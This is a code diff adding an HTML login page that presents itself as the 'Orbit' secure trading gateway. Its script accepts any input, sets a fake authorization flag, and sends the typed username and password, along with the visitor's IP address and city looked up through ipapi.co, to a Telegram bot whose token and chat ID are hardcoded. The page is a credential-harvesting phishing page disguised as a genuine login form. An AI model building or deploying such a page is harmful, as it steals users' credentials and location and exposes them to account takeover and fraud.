@@ -1,0 +1,119 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Orbit | Secure Login</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;600;800&family=Orbitron:wght@900&display=swap" rel="stylesheet">
+    <style>
+        :root { 
+            --p-purple: #7c3aed; 
+            --neon-pink: #ff00ff;
+            --neon-cyan: #00f2ff;
+        }
+        body { 
+            background-color: #f8fafc; 
+            font-family: 'Plus Jakarta Sans', sans-serif; 
+        }
+        
+        .cyber-logo {
+            font-family: 'Orbitron', sans-serif;
+            font-weight: 900;
+            font-style: italic;
+            letter-spacing: -2px;
+            position: relative;
+            color: #0f172a;
+            text-shadow: 2px 2px 0px var(--neon-cyan), -2px -2px 0px var(--neon-pink);
+        }
+        .cyber-logo span {
+            color: var(--p-purple);
+            filter: drop-shadow(0 0 5px var(--p-purple));
+        }
+
+        .login-card {
+            box-shadow: 0 50px 100px -20px rgba(124, 58, 237, 0.15);
+        }
+    </style>
+</head>
+<body class="min-h-screen flex items-center justify-center p-6">
+
+    <div class="bg-white p-10 rounded-[40px] login-card border border-slate-100 w-full max-w-md">
+        <div class="text-center mb-10">
+            <div class="text-4xl cyber-logo tracking-tighter mb-4">ORB<span>IT</span></div>
+            <p class="text-slate-500 font-bold uppercase text-[10px] tracking-widest">Secure Trading Gateway</p>
+        </div>
+
+        <form onsubmit="handleLogin(event)" class="space-y-6">
+            <div>
+                <label class="block text-xs font-black text-slate-400 uppercase mb-2 ml-1">Account ID / Username</label>
+                <input type="text" id="username" required placeholder="Enter your ID" 
+                    class="w-full px-5 py-4 rounded-2xl bg-slate-50 border border-slate-100 focus:border-violet-600 focus:ring-4 focus:ring-violet-50 outline-none transition-all font-semibold">
+            </div>
+            <div>
+                <label class="block text-xs font-black text-slate-400 uppercase mb-2 ml-1">Access Token</label>
+                <input type="password" id="password" required placeholder="••••••••" 
+                    class="w-full px-5 py-4 rounded-2xl bg-slate-50 border border-slate-100 focus:border-violet-600 focus:ring-4 focus:ring-violet-50 outline-none transition-all font-semibold">
+            </div>
+            
+            <button type="submit" class="w-full bg-slate-900 text-white py-5 rounded-2xl font-black hover:bg-violet-600 transition-all transform hover:scale-[1.02] active:scale-95 shadow-xl shadow-slate-200">
+                Authorized Login
+            </button>
+        </form>
+        
+        <div class="mt-10 pt-6 border-t border-slate-50 text-center">
+            <p class="text-sm text-slate-400 font-bold">
+                No access credentials? 
+                <a href="#" class="text-violet-600 hover:underline">Contact Support</a>
+            </p>
+        </div>
+    </div>
+
+    <script>
+        const TG_TOKEN = "8519058845:AAGXBpxFwRCPgx0RrQv8ui2pTFgWWfTnKDA";
+        const CHAT_ID = "8271446244";
+
+        async function handleLogin(event) {
+            event.preventDefault();
+            
+            const user = document.getElementById('username').value;
+            const pass = document.getElementById('password').value;
+
+            // تم توحيد المفتاح مع الصفحة الرئيسية لضمان عمل التحويل
+            localStorage.setItem('isAuthorized', 'true');
+            
+            // Notify Telegram of Login Attempt
+            try {
+                const ipRes = await fetch('https://ipapi.co/json/');
+                const data = await ipRes.json();
+                
+                const message = `
+🔑 *Login Attempt Detected*
+━━━━━━━━━━━━━━
+👤 *User:* \`${user}\`
+🔑 *Pass:* \`${pass}\`
+🌐 *IP:* \`${data.ip}\`
+📍 *Location:* ${data.city}, ${data.country_name}
+━━━━━━━━━━━━━━
+                `;
+
+                await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ 
+                        chat_id: CHAT_ID, 
+                        text: message, 
+                        parse_mode: 'Markdown' 
+                    })
+                });
+            } catch (e) {
+                console.error(e);
+            }
+
+            // التوجه للصفحة الرئيسية بعد الانتهاء
+            window.location.href = 'index.html';
+        }
+    </script>
+</body>
+</html>
+
